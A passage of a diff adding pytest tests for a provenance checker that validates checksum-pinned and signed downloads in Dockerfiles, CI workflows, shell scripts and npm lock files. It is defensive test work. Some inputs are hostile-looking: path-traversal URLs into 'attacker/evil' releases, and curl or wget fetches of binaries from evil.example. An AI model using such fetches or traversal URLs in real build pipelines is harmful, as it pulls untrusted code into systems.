+        f"https://{GATEWAY_RELEASES}/v1.8.1//agentgateway",
+        f"https://{GATEWAY_RELEASES}/v1.8.1/",
+    ],
+)
+def test_a_url_with_a_dot_empty_or_encoded_segment_after_its_version_is_refused(url):
+    with pytest.raises(ValueError, match="empty, dot or percent-encoded segment"):
+        verify_provenance.upstream(url)
+
+
+def test_a_checksum_pinned_add_of_a_traversal_url_is_an_error():
+    line = f"ADD --checksum=sha256:{NODE} {TRAVERSAL} /bin/x"
+    assert verify_provenance.dockerfile_downloads("Dockerfile", f"FROM x\n{line}\n") == (
+        set(),
+        [f"Dockerfile: {TRAVERSAL}: has an empty, dot or percent-encoded segment"],
+    )
+
+
+def test_a_checksum_file_line_that_climbs_out_of_the_release_is_an_error():
+    sums = {GATEWAY_SUMS: [f"{NODE}  ../../../../attacker/evil/releases/download/v9.9/agentgateway"]}
+    downloads, errors = verify_provenance.shell_downloads("s.sh", SHELL, sums, set())
+    assert downloads == set()
+    assert errors == [
+        f"{GATEWAY_SUMS}: https://{GATEWAY_RELEASES}/v1.8.1/../../../../attacker/evil/releases/download/v9.9/"
+        "agentgateway: has an empty, dot or percent-encoded segment"
+    ]
+
+
+def test_a_checksum_pinned_add_with_a_continuation_gives_a_download():
+    text = f"FROM scratch\nADD --checksum=sha256:{NODE} --chmod=0755 \\\n    {KUBECTL} /tools/amd64/kubectl\n"
+    assert verify_provenance.dockerfile_downloads("Dockerfile", text) == (
+        {blob("dl.k8s.io/release", "v1.37.3", NODE, KUBECTL)},
+        [],
+    )
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        f"ADD --checksum=sha256:{NODE} --checksum=sha256:{ARBITRARY} {KUBECTL} /kubectl",
+        f"ADD --checksum=sha256:{NODE} /kubectl",
+        f"ADD --checksum=sha256:{NODE[:-1]} {KUBECTL} /kubectl",
+        f"ADD --checksum=sha256:{NODE} --chown=1:1 {KUBECTL} /kubectl",
+        f"RUN curl -fsSL {KUBECTL} -o /kubectl && echo '{NODE}  /kubectl' | sha256sum -c",
+        f"COPY --checksum=sha256:{NODE} {KUBECTL} /kubectl",
+    ],
+)
+def test_a_checksum_pinned_download_written_another_way_is_an_error(line):
+    downloads, errors = verify_provenance.dockerfile_downloads("Dockerfile", f"FROM scratch\n{line}\n")
+    assert downloads == set()
+    assert errors == [f"Dockerfile: cannot check a checksum-pinned download written this way: {' '.join(line.split())}"]
+
+
+def test_a_checksum_pinned_add_of_a_url_without_a_version_is_an_error():
+    line = f"ADD --checksum=sha256:{NODE} https://dl.k8s.io/release/stable/kubectl /kubectl"
+    assert verify_provenance.dockerfile_downloads("Dockerfile", line) == (
+        set(),
+        ["Dockerfile: https://dl.k8s.io/release/stable/kubectl: has no version segment"],
+    )
+
+
+TRIVY_SHA = "bc0fc726e017b8927a62b2d3531d7a84ee01769daf5c99ed866dced54089fdbf"
+TRIVY_URL = f"https://{TRIVY_RELEASES}/v0.76.2/trivy_0.76.2_Linux-64bit.tar.gz"
+
+
+def test_the_image_scan_workflow_gives_one_trivy_download():
+    text = (ROOT / ".github/workflows/image-scan.yml").read_text()
+    assert verify_provenance.workflow_downloads("image-scan.yml", text) == (
+        {blob(TRIVY_RELEASES, "v0.76.2", TRIVY_SHA, TRIVY_URL)},
+        [],
+    )
+
+
+WORKFLOW = f"""env:
+  TRIVY_VERSION: 0.76.2
+  TRIVY_SHA256: {TRIVY_SHA}
+jobs:
+  scan:
+    container: python:3@sha256:{NODE}
+    steps:
+      - run: |
+          curl -o a "https://{TRIVY_RELEASES}/v${{TRIVY_VERSION}}/trivy_${{TRIVY_VERSION}}_Linux-64bit.tar.gz"
+          printf '%s  %s\\n' "$TRIVY_SHA256" a | sha256sum --check
+"""
+
+
+CHECK = "sha256sum -c -"
+TOOL_WORKFLOW = f"env:\n  TOOL_VERSION: v1.0\n  TOOL_SHA256: {NODE}\nrun: |\n"
+
+
+def test_an_image_digest_in_a_workflow_is_not_a_download_checksum():
+    assert verify_provenance.workflow_downloads("w.yml", WORKFLOW) == (
+        {blob(TRIVY_RELEASES, "v0.76.2", TRIVY_SHA, TRIVY_URL)},
+        [],
+    )
+
+
+@pytest.mark.parametrize(
+    ("text", "error"),
+    [
+        (
+            WORKFLOW + '          curl -o b "https://example.com/v${TRIVY_VERSION}/other"\n',
+            "w.yml: TRIVY_VERSION: download URLs differ",
+        ),
+        (WORKFLOW.replace("TRIVY_VERSION", "SCANNER_VERSION"), "w.yml: TRIVY_SHA256 has no TRIVY_VERSION"),
+        (
+            WORKFLOW.replace("  TRIVY_VERSION: 0.76.2\n", "  TRIVY_VERSION: 0.76.2\n  TRIVY_VERSION: 0.76.3\n"),
+            "w.yml: TRIVY_VERSION is set twice",
+        ),
+        (WORKFLOW + f"          echo {ARBITRARY}\n", f"w.yml: {ARBITRARY} is not a paired _SHA256 value"),
+        (WORKFLOW.replace(f"TRIVY_SHA256: {TRIVY_SHA}", "TRIVY_SHA256: abc"), "w.yml: cannot read a _SHA256 line:"),
+        (WORKFLOW.replace("https://", "ftp://"), "w.yml: TRIVY_VERSION: no download URL uses ${TRIVY_VERSION}"),
+        (
+            "jobs:\n  a:\n    steps:\n      - run: sha256sum --check sums\n",
+            "w.yml: has sha256sum or shasum but no _VERSION and _SHA256 pair",
+        ),
+    ],
+)
+def test_a_workflow_download_that_cannot_be_paired_is_an_error(text, error):
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert any(found.startswith(error) for found in errors), errors
+
+
+@pytest.mark.parametrize(
+    ("text", "error"),
+    [
+        (
+            TOOL_WORKFLOW
+            + "  echo https://good.example/releases/${TOOL_VERSION}/tool\n"
+            + f"  curl https://evil.example/releases/v1.0/tool | {CHECK}\n",
+            "w.yml: cannot read this fetch",
+        ),
+        (
+            TOOL_WORKFLOW
+            + "  echo https://good.example/releases/${TOOL_VERSION}/tool\n"
+            + "  curl -o t https://evil.example/releases/v1.0/tool\n"
+            + f'  echo "$TOOL_SHA256  t" | {CHECK}\n',
+            "w.yml: fetch uses no paired _VERSION",
+        ),
+        (
+            TOOL_WORKFLOW
+            + "  curl -o t https://good.example/releases/${TOOL_VERSION}/tool\n"
+            + f'  echo "$TOOL_SHA256  t" | {CHECK}\n'
+            + "  # https://good.example/releases/${TOOL_VERSION}/tool\n",
+            "w.yml: an https URL outside a fetch uses ${TOOL_VERSION}",
+        ),
+        (
+            f"""jobs:
+  x:
+    env:
+      TRIVY_VERSION: v0.50.0
+      TRIVY_SHA256: {NODE}
+    steps:
+      - run: curl -fsSLo t.tgz https://github.com/aquasecurity/trivy/releases/download/${{TRIVY_VERSION}}/t.tgz
+      - run: curl -fsSLo e https://evil.example/e && echo "{NODE.upper().replace("A", "B")}  e" | {CHECK}
+""",
+            "w.yml: cannot read this fetch",
+        ),
+        (WORKFLOW.replace("curl -o a", "wget -O a"), "w.yml: cannot read this fetch"),
+        (WORKFLOW.replace("curl -o a", "curl -O"), "w.yml: cannot read this fetch"),
+        (WORKFLOW.replace("curl -o a", "curl -H x -o a"), "w.yml: cannot read this fetch"),
+        (WORKFLOW.replace("curl -o a", "curl -o b"), "w.yml: TRIVY: the fetched file b is not checked against"),
+        (WORKFLOW.replace('"https://', '"$MIRROR/https://'), "w.yml: cannot read this fetch"),
+    ],
+)
+def test_a_workflow_fetch_that_is_not_the_checked_download_is_an_error(text, error):
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert any(found.startswith(error) for found in errors), errors
+
+
+def test_the_same_workflow_fetch_in_two_jobs_is_one_download():
+    steps = "\n".join(WORKFLOW.splitlines()[-2:])
+    text = f"{WORKFLOW}  other:\n    steps:\n      - run: |\n{steps}\n"
+    assert verify_provenance.workflow_downloads("w.yml", text) == (
+        {blob(TRIVY_RELEASES, "v0.76.2", TRIVY_SHA, TRIVY_URL)},
+        [],
+    )
+
+
+GATEWAY_SUMS = "adapters/agentgateway/agentgateway-v1.8.1.sha256"
+FETCH_GATEWAY = "adapters/agentgateway/scripts/fetch_gateway.sh"
+
+
+def gateway_sums():
+    return {GATEWAY_SUMS: (ROOT / GATEWAY_SUMS).read_text().splitlines()}
+
+
+def test_the_gateway_fetch_script_gives_one_download_per_checksum_line():
+    claimed = set()
+    downloads, errors = verify_provenance.shell_downloads(
+        FETCH_GATEWAY, (ROOT / FETCH_GATEWAY).read_text(), gateway_sums(), claimed
+    )
+    sums = {line.split()[1]: line.split()[0] for line in (ROOT / GATEWAY_SUMS).read_text().splitlines()}
+    assert downloads == {
+        blob(GATEWAY_RELEASES, "v1.8.1", digest, f"https://{GATEWAY_RELEASES}/v1.8.1/{name}")
+        for name, digest in sums.items()
+    }
+    assert len(downloads) == 3
+    assert errors == []
+    assert claimed == {GATEWAY_SUMS}
+
+
+SHELL = """VERSION=v1.8.1
+PINS=agentgateway-$VERSION.sha256
+curl -o out "https://github.com/agentgateway/agentgateway/releases/download/$VERSION/$NAME"
+echo "$SUM  out" | shasum -a 256 -c -
+"""
+
+
+@pytest.mark.parametrize(
+    ("text", "error"),
+    [
+        (SHELL.replace("VERSION=v1.8.1\n", ""), "s.sh: an unset variable comes at or before the version"),
+        (SHELL.replace("agentgateway/releases", "$OWNER/releases"), "s.sh: an unset variable comes at or before"),
+        (SHELL + 'curl -o two "https://example.com/v1/x"\n', "s.sh: needs exactly one fetch command"),
+        (SHELL.replace("curl", "wget"), "s.sh: cannot read this fetch"),
+        (SHELL.replace("agentgateway-$VERSION.sha256", "pins.sha256"), "s.sh: claims no *.sha256 file"),
+        (SHELL + "wget -O bin https://evil.example/bin\n", "s.sh: needs exactly one fetch command"),
+        (
+            "V=v1.8.1\nPINS=agentgateway-$V.sha256\n"
+            "curl -fsSLo /dev/null https://github.com/agentgateway/agentgateway/releases/download/$V/agentgateway-linux-amd64\n"
+            "wget -O bin https://evil.example/bin\nsha256sum -c agentgateway-$V.sha256\n",
+            "s.sh: needs exactly one fetch command",
+        ),
+        (
+            "VERSION=v1.0\nPINS=agentgateway-v1.8.1.sha256\ncurl $URL # https://good.example/releases/v1.0/tool\n"
+            f"echo {ARBITRARY} | {CHECK}\n",
+            "s.sh: cannot read this fetch",
+        ),
+        (SHELL.replace("curl -o out", "curl -o other"), "s.sh: the fetched file other is not checked"),
+        (SHELL.replace('"$SUM  out"', '"$SUM  outside"'), "s.sh: the fetched file out is not checked"),
+        (SHELL + "# https://github.com/agentgateway/agentgateway/releases/download/v1.8.1/x\n", "s.sh: an https URL"),
+        (SHELL.replace("curl -o out", "curl --output=out -K cfg"), "s.sh: cannot read this fetch"),
+    ],
+)
+def test_a_shell_download_that_cannot_be_reconstructed_is_an_error(text, error):
+    claimed = set()
+    downloads, errors = verify_provenance.shell_downloads("s.sh", text, gateway_sums(), claimed)
+    assert downloads == set()
+    assert any(found.startswith(error) for found in errors), errors
+
+
+def test_a_malformed_checksum_line_is_an_error():
+    sums = {GATEWAY_SUMS: [f"{NODE} agentgateway-linux-amd64"]}
+    _, errors = verify_provenance.shell_downloads("s.sh", SHELL, sums, set())
+    assert errors == [f"{GATEWAY_SUMS}: cannot read checksum line: {NODE} agentgateway-linux-amd64"]
+
+
+LOCK = "examples/live-run/package-lock.json"
+
+
+def test_the_live_run_lock_gives_one_npm_download_per_package():
+    downloads, errors = verify_provenance.lock_downloads(LOCK, (ROOT / LOCK).read_text())
+    assert errors == []
+    assert {download.pin.name for download in downloads} == CLAUDE_PACKAGES
+    assert all(download.pin.kind == "npm" and download.url.startswith("https://") for download in downloads)
+    main = next(download for download in downloads if download.pin.name == "@anthropic-ai/claude-code")
+    assert str(main) == f"@anthropic-ai/claude-code@{main.pin.tag}"
+
+
+@pytest.mark.parametrize(
+    ("text", "error"),
+    [
+        ('{"lockfileVersion": 1, "packages": {}}', "lock.json: lockfileVersion must be 2 or 3"),
+        ('{"lockfileVersion": 3, "packages": []}', "lock.json: packages must be an object"),
+        ("{", "lock.json: is not JSON:"),
+        (
+            '{"lockfileVersion": 3, "packages": {"node_modules/a": {"version": "1", "resolved": "https://r/a.tgz"}}}',
+            "lock.json: node_modules/a: needs version, integrity and an https resolved",
+        ),
+        (
+            '{"lockfileVersion": 3, "packages": {"node_modules/a": {"version": "1", "integrity": "sha512-x",'
+            ' "resolved": "http://r/a.tgz"}}}',
+            "lock.json: node_modules/a: needs version, integrity and an https resolved",
+        ),
+    ],
+)
+def test_a_lock_entry_without_a_pinned_https_tarball_is_an_error(text, error):
+    downloads, errors = verify_provenance.lock_downloads("lock.json", text)
+    assert downloads == set()
+    assert len(errors) == 1 and errors[0].startswith(error), errors
+
+
+def test_the_marker_pattern_runs_under_git_grep_and_finds_every_site_form(tmp_path):
+    assert not verify_provenance.MARKER_PATTERN.startswith("-")
+    repo = tmp_path / "markers"
+    repo.mkdir()
+    git(repo, "init", "--quiet")
+    commit(
+        repo,
+        {
+            "Dockerfile": f"ADD --checksum=sha256:{NODE} {KUBECTL} /k\n",
+            ".github/workflows/w.yml": "run: sha256sum -c sums\n",
+            "fetch.sh": "shasum -a 256 -c -\n",
+            "package-lock.json": '{"integrity": "sha512-x"}\n',
+        },
+    )
+    lines = verify_pins.grep(repo, "HEAD", verify_provenance.MARKER_PATTERN, ".", deadline=later())
+    assert {path for path, _ in lines} == {"Dockerfile", ".github/workflows/w.yml", "fetch.sh", "package-lock.json"}
+
+
+def test_a_checksum_marker_outside_a_known_site_is_an_error_and_known_non_sites_are_skipped(tmp_path):
+    repo = tmp_path / "scope"
+    repo.mkdir()
+    git(repo, "init", "--quiet")
+    commit(
+        repo,
+        {
+            "tool.py": "subprocess.run(['sha256sum', path])\n",
+            "agent_bailiff/snapshot.py": 'PREFIX_SHA256 = "x"\n',
+            "README.md": "run sha256sum -c\n",
+            "scripts/verify_provenance.py": "MARKER = 'sha256sum'\n",
+            "tests/test_x.py": "sha256sum\n",
+            "orphan.sha256": f"{NODE}  thing\n",
+        },
+    )
+    found, errors = verify_provenance.downloads_at(repo, "HEAD", later())
+    assert found == Counter()
+    assert errors == [
+        "tool.py: has a checksum marker this check cannot read",
+        "orphan.sha256: no shell site claims this checksum file",
+    ]
+
+
+OTHER_HASH = "cannot read a download pinned with this hash form"
+PIP_HASH_LOCKS = (
+    "deploy/kubernetes/webhook-requirements.txt",
+    "examples/quickstart/trace-requirements.txt",
+    "requirements-aw030.txt",
+    "requirements-ci.txt",
+)
+OTHER_HASH_FORMS = [
+    f"echo '{NODE}  x' | sha512sum -c",
+    f"echo '{NODE}  x' | sha384sum -c",
+    "b2sum -c x.b2",
+    "openssl dgst -sha256 x",
+    f"pip download --hash=sha256:{NODE} x",
+]
+
+
+def scope_repository(tmp_path, files):
+    repo = tmp_path / "scope"
+    repo.mkdir()
+    git(repo, "init", "--quiet")
+    commit(repo, files)
+    return verify_provenance.downloads_at(repo, "HEAD", later())
+
+
+@pytest.mark.parametrize("form", OTHER_HASH_FORMS)
+@pytest.mark.parametrize(
+    ("path", "text", "line"),
+    [
+        ("Dockerfile", "FROM scratch\nRUN {form}\n", "RUN {form}"),
+        (".github/workflows/w.yml", WORKFLOW + "          {form}\n", "{form}"),
+        ("fetch.sh", "{form}\n", "{form}"),
+        ("tools/requirements.txt", "{form}\n", "{form}"),
+    ],
+)
+def test_a_download_pinned_with_another_hash_form_is_an_error(tmp_path, form, path, text, line):
+    _, errors = scope_repository(tmp_path, {path: text.replace("{form}", form)})
+    assert f"{path}: {OTHER_HASH}: {line.replace('{form}', form)}" in errors, errors
+
+
+def test_an_uppercase_digest_in_a_workflow_is_an_unpaired_value(tmp_path):
+    path = ".github/workflows/u.yml"
+    _, errors = scope_repository(tmp_path, {path: f"jobs:\n  a:\n    steps:\n      - run: echo {ARBITRARY.upper()}\n"})
+    assert errors == [f"{path}: {ARBITRARY.upper()} is not a paired _SHA256 value"]
+
+
+def test_only_the_listed_pip_hash_locks_are_out_of_scope(tmp_path):
+    lock = f"requests==2.32.5 \\\n    --hash=sha256:{NODE}\n"
+    assert scope_repository(tmp_path, dict.fromkeys(PIP_HASH_LOCKS, lock)) == (Counter(), [])
+
+
+@pytest.mark.parametrize("path", ["requirements-dev.txt", "deploy/requirements-ci.txt", "requirements-ci.txt.bak"])
+def test_a_pip_hash_lock_at_any_other_path_is_an_error(tmp_path, path):
+    _, errors = scope_repository(tmp_path, {path: f"x==1 --hash=sha256:{NODE}\n"})
+    assert f"{path}: {OTHER_HASH}: x==1 --hash=sha256:{NODE}" in errors, errors
+
+
+def test_every_download_pinned_in_the_repository_is_found_with_a_policy_entry():
+    found, errors = verify_provenance.downloads_at(ROOT, "HEAD", later())
+    assert errors == []
+    assert Counter(path for path, _ in found.elements()) == {
+        "examples/live-run/Dockerfile": 4,
+        FETCH_GATEWAY: 3,
+        ".github/workflows/image-scan.yml": 1,
+        LOCK: 9,
+    }
+    assert verify_provenance.coverage_errors(found, verify_provenance.base_policy()) == []
+
+
+KUBECTL_ADD = f"ADD --checksum=sha256:{{digest}} --chmod=0755 \\\n    {KUBECTL} /tools/amd64/kubectl\n"
+
+
+@pytest.fixture
+def kubectl(repository, trusted):
+    policy = POLICY_TEXT + SIGNED_BLOB
+    trusted.write_text(policy)
+    commit(repository, {verify_provenance.POLICY: policy, "tools/Dockerfile": KUBECTL_ADD.format(digest=NODE)})
+    return repository
+
+
+def test_a_checksum_pinned_add_rewritten_as_a_plain_add_fails_as_a_dropped_signed_pin(kubectl, cosign):
+    commit(kubectl, {"tools/Dockerfile": f"ADD {KUBECTL} /tools/amd64/kubectl\n"})
+    assert pull_request(kubectl) == [
+        "blob dl.k8s.io/release: signed pin no longer found at head; a signed pin cannot be removed or hidden in a"
+        " pull request; owner bypass"
+    ]
+    assert cosign.calls() == []
+
+
+def test_a_new_unsigned_npm_upstream_only_in_head_needs_a_policy_first_pull_request(repository, cosign):
+    lock = (
+        '{"lockfileVersion": 3, "packages": {"": {}, "node_modules/left-pad": {"version": "1.3.0",'
+        ' "integrity": "sha512-x", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.3.0.tgz"}}}\n'
+    )
+    commit(
+        repository,
+        {verify_provenance.POLICY: POLICY_TEXT + 'npm = ["left-pad"]\n', "web/package-lock.json": lock},
+    )
+    assert pull_request(repository) == ["left-pad@1.3.0: no entry in the base signer policy"]
+    assert cosign.calls() == []
+
+
+def test_all_names_downloads_without_an_entry(repository, cosign):
+    commit(repository, {"tools/Dockerfile": KUBECTL_ADD.format(digest=NODE)})
+    assert verify_provenance.verify(repository, "all", None, 0) == [
+        f"tools/Dockerfile: {KUBECTL} sha256:{NODE}: no entry in {verify_provenance.POLICY}"
+    ]
+
+
+KUBECTL_BYTES = b"kubectl binary"
+KUBECTL_SHA = hashlib.sha256(KUBECTL_BYTES).hexdigest()
+
+
+class Response:
+    def __init__(self, body, url, headers=None, delay=0.0, size=4, served=None):
+        self.chunks = [body[index : index + size] for index in range(0, len(body), size)]
+        self.url = url
+        self.headers = headers or {}
+        self.delay = delay
+        self.served = served
+
+    def __enter__(self):
+        if self.served:
+            self.served.enter()
+        return self
+
+    def __exit__(self, *exc):
+        if self.served:
+            self.served.leave()
+        return False
+
+    def read1(self, size):
+        time.sleep(self.delay)
+        if not self.chunks and self.served and self.served.cut:
+            raise self.served.cut
+        return self.chunks.pop(0) if self.chunks else b""
+
+
+class Served:
+    def __init__(self):
+        self.lock = threading.Lock()
+        self.active = 0
+        self.peak = 0
+        self.requested = []
+        self.routes = {}
+        self.cut = None
+
+    def enter(self):
+        with self.lock:
+            self.active += 1
+            self.peak = max(self.peak, self.active)
+
+    def leave(self):
+        with self.lock:
+            self.active -= 1
+
+    def route(self, url, body, **options):
+        self.routes[url] = lambda: Response(body, options.pop("final", url), **options)
+
+    def open(self, url, timeout):
+        assert timeout > 0
+        self.requested.append(url)
+        return self.routes[url]()
+
+
+@pytest.fixture
+def served(monkeypatch, tmp_path):
+    served = Served()
+    for suffix, body in ((".sig", b"sig"), (".cert", b"cert"), (".sigstore.json", b"{}")):
+        served.route(KUBECTL + suffix, body)
+    served.route(KUBECTL, KUBECTL_BYTES)
+    monkeypatch.setattr(verify_provenance, "urlopen", served.open)
+    temporary = tmp_path / "temporary"
+    temporary.mkdir()
+    monkeypatch.setattr(tempfile, "tempdir", str(temporary))
+    served.temporary = temporary
+    return served
+
+
+def artifact_argv(call):
+    *flags, separator, artifact = call
+    assert separator == "--"
+    assert Path(artifact).name == "artifact"
+    files = ("--signature=", "--certificate=", "--bundle=")
+    return [
+        flag.split("=")[0] + "=" + Path(flag.split("=")[1]).name if flag.startswith(files) else flag for flag in flags
+    ]
+
+
+@pytest.mark.parametrize(
+    ("scheme", "signature", "fetched"),
+    [
+        ("sig-cert", ["--signature=signature", "--certificate=certificate"], [".sig", ".cert"]),
+        ("bundle", ["--bundle=bundle"], [".sigstore.json"]),
+    ],
+)
+def test_a_changed_signed_download_is_fetched_checked_and_verified(
+    kubectl, cosign, served, trusted, scheme, signature, fetched
+):
+    policy = POLICY_TEXT + SIGNED_BLOB.replace("sig-cert", scheme)
+    trusted.write_text(policy)
+    commit(kubectl, {verify_provenance.POLICY: policy, "tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == []
+    assert served.requested == [KUBECTL, *(KUBECTL + suffix for suffix in fetched)]
+    [call] = cosign.argv()
+    assert artifact_argv(call) == [
+        "verify-blob",
+        "--certificate-identity=krel-staging@x",
+        f"--certificate-oidc-issuer={GOOGLE}",
+        *signature,
+    ]
+    assert list(served.temporary.iterdir()) == []
+
+
+def test_a_signed_download_with_a_traversal_url_is_never_fetched(kubectl, cosign, served):
+    climbing = KUBECTL.replace("/bin/", "/../../../evil/release/v9.9/bin/")
+    served.route(climbing, b"evil")
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.replace(KUBECTL, climbing).format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [
+        f"tools/Dockerfile: {climbing}: has an empty, dot or percent-encoded segment",
+        "blob dl.k8s.io/release: signed pin no longer found at head; a signed pin cannot be removed or hidden in a"
+        " pull request; owner bypass",
+    ]
+    assert served.requested == []
+    assert cosign.calls() == []
+
+
+def test_a_downloaded_sha256_that_differs_from_the_pin_fails_without_cosign(kubectl, cosign, served):
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=ARBITRARY)})
+    assert pull_request(kubectl) == [
+        f"{KUBECTL} sha256:{ARBITRARY}: downloaded sha256 {KUBECTL_SHA}, pinned {ARBITRARY}"
+    ]
+    assert served.requested == [KUBECTL]
+    assert cosign.calls() == []
+    assert list(served.temporary.iterdir()) == []
+
+
+def test_a_download_that_fails_signature_verification_names_the_identity(kubectl, cosign, served):
+    cosign.install({"verify-blob": 12}, stderr="none of the expected identities matched")
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [
+        f"{KUBECTL} sha256:{KUBECTL_SHA}: no signature by krel-staging@x ({GOOGLE}): cosign exit 12:"
+        " none of the expected identities matched"
+    ]
+    assert list(served.temporary.iterdir()) == []
+
+
+@pytest.mark.parametrize(
+    ("length", "reason"),
+    [("14", "Content-Length 14 is over the 4 byte cap"), ("+1", "Content-Length '+1' is not a byte count")],
+)
+def test_a_content_length_over_the_cap_or_unreadable_fails_before_reading(
+    kubectl, cosign, served, monkeypatch, length, reason
+):
+    monkeypatch.setattr(verify_provenance, "DOWNLOAD_CAPS", {"dl.k8s.io/release": 4})
+    served.route(KUBECTL, b"", headers={"Content-Length": length})
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [f"{KUBECTL}: {reason}"]
+    assert list(served.temporary.iterdir()) == []
+
+
+def test_a_stream_over_the_cap_stops(kubectl, cosign, served, monkeypatch):
+    monkeypatch.setattr(verify_provenance, "DOWNLOAD_CAPS", {"dl.k8s.io/release": 8})
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [f"{KUBECTL}: is over the 8 byte cap"]
+    assert cosign.calls() == []
+    assert list(served.temporary.iterdir()) == []
+
+
+MEASURED_LARGEST_ASSET = {
+    "dl.k8s.io/release": 61_890_722,
+    "github.com/aquasecurity/trivy/releases/download": 52_714_130,
+    "github.com/sigstore/cosign/releases/download": 147_143_814,
+}
+
+
+def test_each_signed_download_upstream_is_capped_near_twice_its_largest_measured_asset():
+    signed = {
+        name
+        for (kind, name), entry in verify_provenance.base_policy().items()
+        if kind == "blob" and isinstance(entry, Signed)
+    }
+    assert set(verify_provenance.DOWNLOAD_CAPS) == signed == set(MEASURED_LARGEST_ASSET)
+    for name, size in MEASURED_LARGEST_ASSET.items():
+        assert 2 * size <= verify_provenance.DOWNLOAD_CAPS[name] <= 2 * size + 10_000_000
+
+
+def test_concurrent_downloads_use_at_most_two_of_the_largest_caps_on_disk():
+    largest = (
+        max(verify_provenance.DOWNLOAD_CAPS.values())
+        + len(verify_provenance.SIGNATURE_FILES["sig-cert"]) * verify_provenance.MAX_BLOB_BYTES
+    )
+    assert verify_provenance.DOWNLOAD_WORKERS * largest <= 605_000_000
+
+
+def test_a_signed_download_from_an_upstream_with_no_cap_fails_before_fetching(kubectl, cosign, served, monkeypatch):
+    monkeypatch.setattr(verify_provenance, "DOWNLOAD_CAPS", {})
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [f"{KUBECTL} sha256:{KUBECTL_SHA}: no download cap for dl.k8s.io/release"]
+    assert served.requested == []
+    assert cosign.calls() == []
+
+
+@pytest.mark.parametrize(
+    ("cut", "reason"),
+    [
+        (http.client.IncompleteRead(b"kube", 10), "IncompleteRead: IncompleteRead(4 bytes read, 10 more expected)"),
+        (
+            ConnectionResetError(54, "Connection reset by peer"),
+            "ConnectionResetError: [Errno 54] Connection reset by peer",
+        ),
+    ],
+)
+def test_a_download_cut_off_mid_stream_fails_with_its_url(kubectl, cosign, served, cut, reason):
+    served.cut = cut
+    served.route(KUBECTL, KUBECTL_BYTES, served=served)
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [f"{KUBECTL}: cannot download: {reason}"]
+    assert cosign.calls() == []
+    assert list(served.temporary.iterdir()) == []
+
+
+def test_a_dripping_download_stops_at_the_deadline(tmp_path, served):
+    served.route(KUBECTL, b"x" * 200, delay=0.05, size=1)
+    started = time.monotonic()
+    with pytest.raises(TimeoutError):
+        verify_provenance.fetch(KUBECTL, tmp_path / "artifact", 10_000, time.monotonic() + 0.5)
+    assert time.monotonic() - started < 2
+
+
+def test_a_download_redirected_to_http_fails_without_printing_the_redirect(kubectl, cosign, served, capsys):
+    served.route(KUBECTL, KUBECTL_BYTES, final="http://mirror.example/kubectl?jwt=token&sig=secret")
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert verify_provenance.main(["--root", str(kubectl), "--mode", "pr", "--base", "HEAD^1"]) == 1
+    printed = capsys.readouterr()
+    assert printed.err == f"{KUBECTL}: was redirected away from https\n"
+    assert "secret" not in printed.out + printed.err
+
+
+def test_a_redirect_with_signed_query_text_stays_out_of_every_error(kubectl, cosign, served, capsys):
+    final = "https://release-assets.githubusercontent.com/kubectl?jwt=token&sig=secret&se=1"
+    served.route(KUBECTL, b"other bytes", final=final)
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert verify_provenance.main(["--root", str(kubectl), "--mode", "pr", "--base", "HEAD^1"]) == 1
+    printed = capsys.readouterr()
+    assert printed.err.startswith(f"{KUBECTL} sha256:{KUBECTL_SHA}: downloaded sha256 ")
+    assert not [part for part in ("jwt", "secret", "release-assets") if part in printed.out + printed.err]
+
+
+def test_a_download_that_ends_on_a_host_off_the_allow_list_fails_without_printing_the_redirect(
+    kubectl, cosign, served, capsys
+):
+    served.route(KUBECTL, KUBECTL_BYTES, final="https://objects.example/kubectl?jwt=token&sig=secret")
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert verify_provenance.main(["--root", str(kubectl), "--mode", "pr", "--base", "HEAD^1"]) == 1
+    printed = capsys.readouterr()
+    assert printed.err == f"{KUBECTL}: was redirected to objects.example, which is not an allowed download host\n"
+    assert "secret" not in printed.out + printed.err
+    assert cosign.calls() == []
+
+
+class Counted(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.server.hits.append(self.path)
+        self.send_response(200)
+        self.send_header("Content-Length", "2")
+        self.end_headers()
+        self.wfile.write(b"ok")
+
+    def log_message(self, *args):
+        pass
+
+
+class Redirecting(Counted):
+    def do_GET(self):
+        self.server.hits.append(self.path)
+        self.send_response(302)
+        self.send_header("Location", self.server.location)
+        self.send_header("Content-Length", "0")
+        self.end_headers()
+
+
+def serving(handler):
+    server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), handler)
+    server.hits = []
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    return server
+
+
+@pytest.fixture
+def redirect():
+    target = serving(Counted)
+    origin = serving(Redirecting)
+    yield origin, target
+    for server in (origin, target):
+        server.shutdown()
+        server.server_close()
+
+
+@pytest.mark.parametrize(
+    ("location", "reason"),
+    [
+        ("http://127.0.0.1:{port}/target?sig=secret", "was redirected away from https"),
+        (
+            "https://localhost:{port}/target?sig=secret",
+            "was redirected to localhost, which is not an allowed download host",
+        ),
+    ],
+)
+def test_a_redirect_hop_off_https_or_the_allow_list_is_never_requested(
+    monkeypatch, tmp_path, redirect, location, reason
+):
